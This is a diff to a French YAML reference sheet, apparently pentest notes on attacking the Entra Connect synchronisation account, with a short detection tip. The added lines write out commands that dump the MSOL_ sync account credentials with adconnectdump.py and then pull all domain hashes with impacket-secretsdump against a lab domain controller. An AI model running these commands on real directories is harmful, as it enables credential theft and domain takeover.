@@ -27,5 +27,6 @@ sections:
       - "**Détection** : alerte sur les connexions admin global du compte de synchronisation ; serveur en Tier 0."
   - titre: Outils
     points:
-      - "`SyncAttack` (fox-it)"
-      - "`AzureADConnectAuthentication` (dirkjanm)"
+
+      - "Même outillage que la fiche « Compte de synchronisation » : `adconnectdump.py -k -no-pass -dc-ip 10.0.0.10 'DOMAINE\\administrateur@aadconnect.domaine.lab'` (dirkjanm/adconnectdump) rend le compte `MSOL_…`, puis `impacket-secretsdump -just-dc domaine.lab/MSOL_xxxx:motdepasse@10.0.0.10`."
+      - "La bascule vers admin global se joue ensuite dans Entra Connect (règles de synchronisation) ; les anciens dépôts `SyncAttack` (fox-it) et `AzureADConnectAuthentication` (dirkjanm) ont été supprimés — ne pas les citer comme sources exécutables."
